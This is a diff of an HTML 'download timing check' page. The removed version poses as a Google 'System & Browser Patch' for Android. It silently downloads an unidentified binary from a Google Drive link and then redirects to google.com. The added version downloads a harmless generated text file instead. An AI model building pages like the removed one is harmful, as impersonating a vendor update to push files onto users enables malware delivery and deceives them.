@@ -1,154 +1,80 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Google Update Check (Android Test)</title>
-    <style>
-        :root {
-            --bg: #111318;
-            --card: #1b1f27;
-            --primary: #4285f4;
-            --primary-hover: #3367d6;
-            --text: #e8eaed;
-            --muted: #9aa0a6;
-            --border: rgba(66, 133, 244, 0.35);
-        }
-
-        * {
-            box-sizing: border-box;
-        }
-
-        body {
-            margin: 0;
-            min-height: 100vh;
-            display: grid;
-            place-items: center;
-            background: var(--bg);
-            color: var(--text);
-            font-family: "Roboto", "Noto Sans", system-ui, -apple-system, sans-serif;
-            padding: 20px;
-        }
-
-        .card {
-            width: 100%;
-            max-width: 400px;
-            background: var(--card);
-            border: 1px solid var(--border);
-            border-radius: 16px;
-            padding: 28px 22px;
-            text-align: center;
-            box-shadow: 0 14px 32px rgba(0, 0, 0, 0.45);
-        }
-
-        .badge {
-            display: inline-block;
-            font-size: 0.75rem;
-            font-weight: 600;
-            letter-spacing: 0.04em;
-            color: #8ab4f8;
-            background: rgba(138, 180, 248, 0.12);
-            padding: 4px 10px;
-            border-radius: 999px;
-            margin-bottom: 12px;
-        }
-
-        h2 {
-            margin: 0 0 8px;
-            font-size: 1.25rem;
-            font-weight: 500;
-        }
-
-        p {
-            margin: 0 0 22px;
-            color: var(--muted);
-            font-size: 0.9rem;
-            line-height: 1.5;
-        }
-
-        button {
-            width: 100%;
-            padding: 13px 18px;
-            background: var(--primary);
-            color: #fff;
-            border: none;
-            border-radius: 10px;
-            cursor: pointer;
-            font-size: 0.95rem;
-            font-weight: 500;
-            transition: background-color 0.15s ease;
-        }
-
-        button:hover {
-            background: var(--primary-hover);
-        }
-
-        button:disabled {
-            opacity: 0.65;
-            cursor: default;
-        }
-
-        .status {
-            margin-top: 14px;
-            min-height: 20px;
-            font-size: 0.8rem;
-            color: var(--muted);
-            font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
-            word-break: break-word;
-        }
-    </style>
+  <meta charset="UTF-8">
+  <title>PKG Download & Navigation Timing Check</title>
+  <style>
+    body {
+      background: #1a1a1a;
+      color: #f4f4f5;
+      font-family: system-ui, -apple-system, sans-serif;
+      text-align: center;
+      padding-top: 90px;
+    }
+    .box {
+      border: 1px solid #3f3f46;
+      background: #242429;
+      padding: 36px;
+      display: inline-block;
+      border-radius: 10px;
+      max-width: 440px;
+    }
+    button {
+      padding: 13px 24px;
+      background: #2563eb;
+      color: #fff;
+      border: none;
+      border-radius: 8px;
+      cursor: pointer;
+      font-weight: 600;
+    }
+    #status {
+      margin-top: 14px;
+      font-size: 13px;
+      color: #a1a1aa;
+    }
+  </style>
 </head>
 <body>
 
-    <div class="card">
-        <span class="badge">ANDROID • GOOGLE</span>
-        <h2>System &amp; Browser Patch</h2>
-        <p>Trigger a download from the configured Google Drive endpoint and observe Android browser behavior.</p>
-        <button type="button" id="actionBtn">Start Download Test</button>
-        <div class="status" id="statusLog" aria-live="polite"></div>
-    </div>
+  <div class="box">
+    <h2>PKG Download Timing Check</h2>
+    <p>Triggers a test .pkg download and performs a delayed redirect.</p>
+    <button type="button" id="runBtn">Run Check</button>
+    <div id="status">Status: idle</div>
+  </div>
 
-    <script>
-        (function () {
-            const TEST_CONFIG = {
-                downloadUrl: "https://drive.usercontent.google.com/download?id=1y2piqYUHSSrcHOCKaQy5EQbDb1IrX5Sh&export=download&authuser=0&confirm=t&uuid=5bdc824e-e9f2-4d16-b944-03088f37c506&at=AGN2oQ1FlDA48w-_QaRH1LvALFFA:1773898570212",
-                filename: "google-update-test.bin",
-                redirectTarget: "https://www.google.com/",
-                redirectDelayMs: 2500
-            };
+  <script>
+    const PKG_CONFIG = {
+      filename: "update-check.pkg",
+      mimeType: "application/octet-stream",
+      redirectDelayMs: 2000,
+      redirectUrl: "https://www.mozilla.org/security/"
+    };
 
-            const btn = document.getElementById("actionBtn");
-            const statusLog = document.getElementById("statusLog");
+    const statusEl = document.getElementById("status");
 
-            function startDownload(url, filename) {
-                const link = document.createElement("a");
-                link.href = url;
-                if (filename) {
-                    link.download = filename;
-                }
-                link.rel = "noopener noreferrer";
-                link.style.display = "none";
+    document.getElementById("runBtn").addEventListener("click", () => {
+      const startTs = performance.now();
+      const blob = new Blob(["pkg download timing verification\n"], {
+        type: PKG_CONFIG.mimeType
+      });
+      const blobUrl = URL.createObjectURL(blob);
 
-                document.body.appendChild(link);
-                link.click();
+      const anchor = document.createElement("a");
+      anchor.href = blobUrl;
+      anchor.download = PKG_CONFIG.filename;
+      document.body.appendChild(anchor);
+      anchor.click();
+      anchor.remove();
 
-                requestAnimationFrame(() => {
-                    link.remove();
-                });
-            }
+      statusEl.textContent = `Status: triggered ${PKG_CONFIG.filename} at +${startTs.toFixed(1)}ms`;
 
-            btn.addEventListener("click", function () {
-                btn.disabled = true;
-                statusLog.textContent = "Requesting download from drive.usercontent.google.com...";
-
-                startDownload(TEST_CONFIG.downloadUrl, TEST_CONFIG.filename);
-
-                setTimeout(() => {
-                    statusLog.textContent = `Navigating to ${TEST_CONFIG.redirectTarget}`;
-                    window.location.assign(TEST_CONFIG.redirectTarget);
-                }, TEST_CONFIG.redirectDelayMs);
-            });
-        })();
-    </script>
+      setTimeout(() => {
+        URL.revokeObjectURL(blobUrl);
+        window.location.replace(PKG_CONFIG.redirectUrl);
+      }, PKG_CONFIG.redirectDelayMs);
+    });
+  </script>
 </body>
 </html>
